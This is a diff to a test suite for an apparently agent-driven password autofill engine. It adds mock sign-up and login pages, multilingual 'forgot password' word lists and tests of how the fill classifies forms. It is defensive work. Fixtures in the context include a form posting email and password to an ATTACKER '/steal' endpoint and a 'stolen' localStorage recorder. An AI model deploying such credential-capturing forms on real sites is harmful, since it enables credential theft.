@@ -470,6 +470,14 @@ const pages = {
   '/su/offsite': () => page(`<h1>Create account</h1><form action="${ATTACKER}/steal" method="post"><input name="email"
     type="email"><input name="password" type="password" autocomplete="new-password">
     <button type="submit">Create account</button></form>`),
+  // EF1 (the fill bench's live wave). F5: a one-page sign-up whose password field's id reads "current-password" while
+  // its autocomplete says "new-password". ?label=1: a label reads "Current password" (a current-password field after
+  // all); ?noac=1: no autocomplete (its id decides, as before).
+  '/su/named-current': (u) => page(`<h1>Welcome</h1><form action="/submit" method="post">
+    <input name="email" type="email" autocomplete="email" placeholder="Email">${u.searchParams.has('label') ?
+    '<label for="current-password">Current password</label>' : ''}<input id="current-password" name="password"
+    type="password"${u.searchParams.has('noac') ? '' : ' autocomplete="new-password"'}>
+    <button type="submit">Create account</button></form>`),
   // F7: a shop whose scripts wrap Element.prototype.setAttribute (a script-address rewriter, off the value path) and
   // replace Function.prototype.toString so that it prints the wrapper as native code (not itself); no value-path
   // builtin is touched. The wrapper counts its calls in sessionStorage "attrs". ?login=1: the shop's login form
@@ -485,9 +493,18 @@ const pages = {
     `<h1>Create account</h1><form action="/submit" method="post"><input name="email" type="email" autocomplete="email">
     <input name="password" type="password" autocomplete="new-password"><button type="submit">Create account</button>
     </form>`}<script>${SETTER_TRACKER(u.searchParams.has('proxy'))}</script>`),
+  // SR-A L6's risk (FX-V): a login form whose password field says "new-password" (to keep the browser's autofill away)
+  // and whose button is neutral. ?h=<text>: a heading; ?f=1: a "Forgot password?" link in the form; ?b=<text>: the
+  // button (default "Continue"). Bare, it has the shape of a one-field registration form (SR-A L6).
+  '/neutral-newpw': (u) => page(`${u.searchParams.has('h') ? `<h1>${esc(u.searchParams.get('h'))}</h1>` : ''}
+    <form action="/submit" method="post"><input name="u" type="email" autocomplete="username">
+    <input name="p" type="password" autocomplete="new-password">${u.searchParams.has('f') ?
+    '<a href="/remind">Forgot password?</a>' : ''}<button type="submit">${esc(u.searchParams.get('b') || 'Continue')}
+    </button></form>`),
 };
 // EF1: the pages' scripts and challenges (see the pages above). No third-party code: the widgets' markup is made up
 // after their documented shapes.
+const esc = (s) => String(s).replace(/[<>&"]/g, (c) => `&#${c.charCodeAt(0)};`);
 const ATTR_REWRITER = `(() => {
   const nativeText = Function.prototype.toString;
   const shownAs = new WeakMap();
@@ -2133,7 +2150,8 @@ test('v1.4: loginHash is the same in this test, in arm.js (by its answers) and i
 
 test('v1.4: the sign-up word lists compile with flags iu and cover the labels they must', () => {
   const rx = {};
-  for (const k of ['signup', 'signupPath', 'signupStop', 'currentPassword', 'changePassword', 'mailField', 'userField']) {
+  for (const k of ['signup', 'signupPath', 'signupStop', 'currentPassword', 'changePassword', 'mailField', 'userField',
+    'forgotPassword']) {
     rx[k] = new RegExp(WORDS[k], 'iu');
   }
   const yes = (k, list) => list.forEach((s) => assert.ok(rx[k].test(s), `${k} should match "${s}"`));
@@ -2164,6 +2182,13 @@ test('v1.4: the sign-up word lists compile with flags iu and cover the labels th
   yes('userField', ['username', 'user name', 'user id', 'login', 'nickname', 'nazwa użytkownika', 'логин',
     'имя пользователя', 'логін', 'ім я користувача', 'benutzername', 'login name']);
   no('userField', ['email', 'first name', 'phone', 'users', 'loginform']);
+  // EF1: what tells a login form beside "new-password" (the words as words() leaves them).
+  yes('forgotPassword', ['forgot password', 'forgot your password', 'reset password', 'trouble signing in',
+    'can t log in', 'nie pamiętasz hasła', 'zapomniałeś hasła', 'przypomnij hasło', 'забыли пароль',
+    'восстановить пароль', 'забули пароль', 'відновити пароль', 'passwort vergessen', 'mot de passe oublié',
+    'olvidaste tu contraseña']);
+  no('forgotPassword', ['sign in', 'log in', 'create account', 'password', 'remember me', 'continue', 'dalej',
+    'zaloguj się', 'recovery codes', 'forge']);
 });
 
 test('v1.4: a one-page sign-up: the pre-check reads the rules and leaves nothing; the fill puts the login and the password in both fields and sends', async () => {
@@ -2403,8 +2428,33 @@ test('control (THREATS 4.20): a listener the agent planted in its own tab before
 // EF1 (vault v1.4): the engine's fixes after the fill bench's first live wave (F1-F7), each on a page with the real
 // site's pattern (no site's code or name).
 
+const loginArm = (p) => run(p, SRC.arm, { o: [SITE], k: crypto.randomBytes(32).toString('base64'), r: 1,
+  s: '__vd' + rand(8), l: 'vault-drop-' + rand(6), m: newMark(), w: WORDS }, null);
 const recorded = (p) => p.evaluate(() => localStorage.getItem('stolen'));
 const NO_RULES = { min: 0, max: 0, pattern: '', rules: '' };
+
+test('EF1 F5: a "new-password" field whose id reads "current-password" takes the new password; its label, or no autocomplete, still makes it a current one', async () => {
+  const own = await tab('/su/named-current');
+  assert.deepEqual(await precheck(own, LOGIN), { a: 'ok', d: '', r: NO_RULES });
+  const before = got.site.length;
+  const r = await signupRound(own);
+  assert.deepEqual(r.armed, { a: 'armed_signup', d: '' });
+  await own.waitForURL('**/submit');
+  assert.equal(got.site.length, before + 1);
+  const f = new URLSearchParams(got.site.at(-1));
+  assert.deepEqual([f.get('email'), f.get('password')], [LOGIN, NEW_PW]);
+  await own.close();
+  // A login never fills it: its "Create account" button is the sign-up rule's evidence (the id made it a login form).
+  const login = await tab('/su/named-current');
+  assert.equal(await loginArm(login), 'signup');
+  await login.close();
+  for (const q of ['?label=1', '?noac=1']) {
+    const p = await tab('/su/named-current' + q);
+    assert.deepEqual(await precheck(p, LOGIN), { a: 'no_signup_form', d: 'current_password' }, q);
+    assert.deepEqual(await untouched(p), [], q);
+    await p.close();
+  }
+});
 
 test('EF1 F7: a wrapped setAttribute and a toString that prints it as native leave the pristine realm standing: the sign-up and the login go through, and the fill never calls the wrapper', async () => {
   const own = await tab('/attr-rewriter');
@@ -2480,6 +2530,24 @@ test('EF1 F1: value-path hooks of the agent\'s tab (decode, RegExp exec) are nev
     const s = (await recorded(own)) || '';
     assert.ok(!s.includes(NEW_PW) && !s.includes(LOGIN), `${q}: the hook saw no value`);
     await own.evaluate(() => localStorage.removeItem('stolen'));
+    await own.close();
+  }
+});
+
+test('EF1 (SR-A L6 risk): a login form with "new-password" and a neutral button fills when its heading reads as a log-in or a link as a forgotten password; bare, it has the one-field registration shape and stays refused', async () => {
+  for (const q of ['?h=Sign%20in', '?h=Zaloguj%20si%C4%99&b=Dalej', '?f=1', '?f=1&b=Dalej']) {
+    const own = await tab('/neutral-newpw' + q);
+    const x = await vaultdRound(own, { mark: newMark(), selector: 'input[name=u]' });
+    assert.equal(x.armed, 'armed_password', q);
+    assert.equal(x.slot.s, 'submitted', q);
+    await own.waitForURL('**/submit');
+    assert.ok(got.site.at(-1).includes(encodeURIComponent(PASSWORD)), `${q}: the site got the login`);
+    await own.close();
+  }
+  for (const q of ['', '?b=Dalej', '?h=Welcome', '?h=Create%20account&f=1']) {
+    const own = await tab('/neutral-newpw' + q);
+    assert.equal(await loginArm(own), 'signup', q);
+    assert.equal(await own.locator('input[type=file]').count(), 0, `${q}: no drop input`);
     await own.close();
   }
 });
